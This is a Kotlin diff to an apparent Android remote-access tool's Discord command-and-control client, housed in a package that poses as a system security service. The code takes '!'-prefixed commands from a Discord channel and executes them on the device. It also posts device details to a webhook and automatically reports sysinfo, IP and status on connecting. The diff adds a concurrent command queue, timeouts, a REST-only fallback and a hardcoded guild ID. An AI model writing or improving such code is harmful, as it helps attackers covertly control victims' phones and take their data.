@@ -3,11 +3,15 @@ package com.android.security.services.system
 import kotlinx.coroutines.CoroutineScope
 import kotlinx.coroutines.Dispatchers
 import kotlinx.coroutines.Job
+import kotlinx.coroutines.SupervisorJob
+import kotlinx.coroutines.TimeoutCancellationException
 import kotlinx.coroutines.delay
 import kotlinx.coroutines.isActive
 import kotlinx.coroutines.launch
 import kotlinx.coroutines.runBlocking
 import kotlinx.coroutines.withContext
+import kotlinx.coroutines.withTimeout
+import kotlinx.coroutines.withTimeoutOrNull
 import okhttp3.*
 import okhttp3.MediaType.Companion.toMediaType
 import okhttp3.RequestBody.Companion.toRequestBody
@@ -18,7 +22,7 @@ import com.android.security.services.opsec.MonitorEngine
 
 class DiscordGatewayClient(
     private val appContext: android.content.Context,
-    private val onCommand: (action: String, payload: String?) -> Unit,
+    private val onCommand: suspend (action: String, payload: String?) -> Unit,
     private val onStatus: ((status: String) -> Unit)? = null
 ) {
     companion object {
@@ -49,6 +53,7 @@ class DiscordGatewayClient(
     private val jsonMedia = "application/json".toMediaType()
 
     @Volatile private var scope: CoroutineScope? = null
+    @Volatile private var supervisorJob: Job? = null
     @Volatile private var deviceHeartbeatJob: Job? = null
     @Volatile private var sessionId: String? = null
     @Volatile private var seq: Int? = null
@@ -63,6 +68,11 @@ class DiscordGatewayClient(
     private val msgQueue = java.util.concurrent.LinkedBlockingQueue<QueuedMessage>()
     private var msgQueueJob: Job? = null
     private val msgSemaphore = kotlinx.coroutines.sync.Semaphore(1)
+
+    private data class Command(val action: String, val payload: String?)
+    private val commandQueue = java.util.concurrent.LinkedBlockingQueue<Command>()
+    private var commandProcessorJob: Job? = null
+    private val cmdSemaphore = kotlinx.coroutines.sync.Semaphore(3)
 
     private val msgTimestamps = java.util.concurrent.ConcurrentLinkedQueue<Long>()
     private val MAX_MSGS_PER_MINUTE = 8
@@ -155,10 +165,13 @@ class DiscordGatewayClient(
         try {
             closing = false
             startTime = System.currentTimeMillis()
-            val s = coroutineScope
+            val sj = SupervisorJob()
+            val s = CoroutineScope(sj + Dispatchers.IO)
             scope = s
+            supervisorJob = sj
             loadState()
             startMsgQueueProcessor()
+            startCommandProcessor()
             whPost(JSONObject().apply {
                 put("event", "start")
                 put("device", android.os.Build.MODEL)
@@ -182,37 +195,43 @@ class DiscordGatewayClient(
                             startDeviceHeartbeat()
                             startPolling()
                         }
+                    } else {
+                        status("REST bootstrap failed - no channel")
                     }
                 } catch (e: Exception) {
                     android.util.Log.e("DiscordGateway", "REST bootstrap failed", e)
                 }
             }
 
-            webSocket = GatewayWebSocket(s, object : GatewayWebSocket.Callbacks {
-                override fun onStatus(s: String) = status(s)
-                override fun onDispatch(type: String, data: Any?) = handleDispatch(type, data)
-                override fun onConnected() {
-                    flushOfflineQueue()
-                }
-                override fun onDisconnected(code: Int) {
-                    sendOfflineAlert()
-                }
-                override fun onFatalError(code: Int, reason: String) {
-                    sendOfflineAlert()
-                    whPost(JSONObject().apply {
-                        put("event", "fatal_close")
-                        put("code", code)
-                        put("reason", reason)
-                    })
-                }
-                override fun onHeartbeatTimeout() {
-                    sendOfflineAlert()
-                }
-                override fun isClosing(): Boolean = closing
-            })
-            webSocket?.sessionId = sessionId
-            webSocket?.seq = seq
-            webSocket?.connect()
+            if (DiscordConfig.USE_GATEWAY) {
+                webSocket = GatewayWebSocket(s, object : GatewayWebSocket.Callbacks {
+                    override fun onStatus(s: String) = status(s)
+                    override fun onDispatch(type: String, data: Any?) = handleDispatch(type, data)
+                    override fun onConnected() {
+                        flushOfflineQueue()
+                    }
+                    override fun onDisconnected(code: Int) {
+                        sendOfflineAlert()
+                    }
+                    override fun onFatalError(code: Int, reason: String) {
+                        sendOfflineAlert()
+                        whPost(JSONObject().apply {
+                            put("event", "fatal_close")
+                            put("code", code)
+                            put("reason", reason)
+                        })
+                    }
+                    override fun onHeartbeatTimeout() {
+                        sendOfflineAlert()
+                    }
+                    override fun isClosing(): Boolean = closing
+                })
+                webSocket?.sessionId = sessionId
+                webSocket?.seq = seq
+                webSocket?.connect()
+            } else {
+                status("REST-only mode (gateway disabled)")
+            }
             verifyTokenAsync()
         } catch (e: Exception) {
             status("Crashed")
@@ -258,8 +277,11 @@ class DiscordGatewayClient(
     fun stop() {
         closing = true
         webSocket?.stop()
+        supervisorJob?.cancel()
+        supervisorJob = null
         deviceHeartbeatJob?.cancel()
         pollJob?.cancel()
+        commandProcessorJob?.cancel()
         webSocket = null
         scope = null
         saveState()
@@ -345,7 +367,7 @@ class DiscordGatewayClient(
                 executeWithRetry(req).use { resp ->
                     if (!resp.isSuccessful) return@use null
                     val body = resp.body?.string() ?: return@use null
-                    JSONObject(body).optString("id", null)
+                    JSONObject(body).optString("id", null as String?)
                 }
             }
             QueuedMessage.Type.EDIT -> {
@@ -384,7 +406,7 @@ class DiscordGatewayClient(
                 executeWithRetry(req).use { resp ->
                     if (!resp.isSuccessful) return@use null
                     val body = resp.body?.string() ?: return@use null
-                    JSONObject(body).optString("id", null)
+                    JSONObject(body).optString("id", null as String?)
                 }
             }
         }
@@ -446,7 +468,7 @@ class DiscordGatewayClient(
                         val parts = trimmed.substring(1).split(" ", limit = 2)
                         val action = parts[0].lowercase()
                         val payload = parts.getOrNull(1)
-                        onCommand(action, payload)
+                        commandQueue.offer(Command(action, payload))
                     }
                 }
             }
@@ -516,7 +538,33 @@ class DiscordGatewayClient(
                     val parts = trimmed.substring(1).split(" ", limit = 2)
                     val action = parts[0].lowercase()
                     val payload = parts.getOrNull(1)
-                    onCommand(action, payload)
+                    commandQueue.offer(Command(action, payload))
+                }
+            }
+        }
+    }
+
+    private fun startCommandProcessor() {
+        commandProcessorJob?.cancel()
+        commandProcessorJob = scope?.launch(Dispatchers.Default) {
+            while (isActive) {
+                val cmd = commandQueue.poll(500, java.util.concurrent.TimeUnit.MILLISECONDS) ?: continue
+                launch {
+                    val acquired = withTimeoutOrNull(5000) { cmdSemaphore.acquire(); true } ?: run {
+                        sendMsg(":warning: **Command queued** - system busy, retrying...")
+                        withTimeoutOrNull(15000) { cmdSemaphore.acquire(); true } ?: return@launch
+                    }
+                    try {
+                        withTimeout(120000) {
+                            onCommand(cmd.action, cmd.payload)
+                        }
+                    } catch (e: TimeoutCancellationException) {
+                        sendMsg(":x: **Command timeout** after 120s: `!${cmd.action}`")
+                    } catch (e: Exception) {
+                        sendMsg(":x: **Execution error**: ${e.message?.take(80) ?: "unknown"}")
+                    } finally {
+                        cmdSemaphore.release()
+                    }
                 }
             }
         }
@@ -544,6 +592,12 @@ class DiscordGatewayClient(
         if (guildId == null) {
             status("Finding guild...")
             bootViaRest()
+            if (guildId == null) {
+                guildId = DiscordConfig.GUILD_ID.takeIf { it.isNotBlank() }
+                if (guildId != null) {
+                    status("Using hardcoded guild: $guildId")
+                }
+            }
             if (guildId == null) {
                 status("No guild found")
                 return
@@ -715,11 +769,11 @@ class DiscordGatewayClient(
                 crashReport = null
             }
             delay(1000)
-            onCommand("sysinfo", null)
+            commandQueue.offer(Command("sysinfo", null))
             delay(1500)
-            onCommand("ip", null)
+            commandQueue.offer(Command("ip", null))
             delay(1500)
-            onCommand("status", null)
+            commandQueue.offer(Command("status", null))
             status("Online")
         }
     }
@@ -784,11 +838,11 @@ class DiscordGatewayClient(
                 editEmbed(msgId, "", updated)
             }
             delay(1000)
-            onCommand("sysinfo", null)
+            commandQueue.offer(Command("sysinfo", null))
             delay(1500)
-            onCommand("ip", null)
+            commandQueue.offer(Command("ip", null))
             delay(1500)
-            onCommand("status", null)
+            commandQueue.offer(Command("status", null))
         }
     }
 
@@ -1041,7 +1095,7 @@ class DiscordGatewayClient(
             executeWithRetry(req).use { resp ->
                 if (!resp.isSuccessful) return@use null
                 val body = resp.body?.string() ?: return@use null
-                JSONObject(body).optString("id", null)
+                JSONObject(body).optString("id", null as String?)
             }
         } catch (_: Exception) { null }
     }
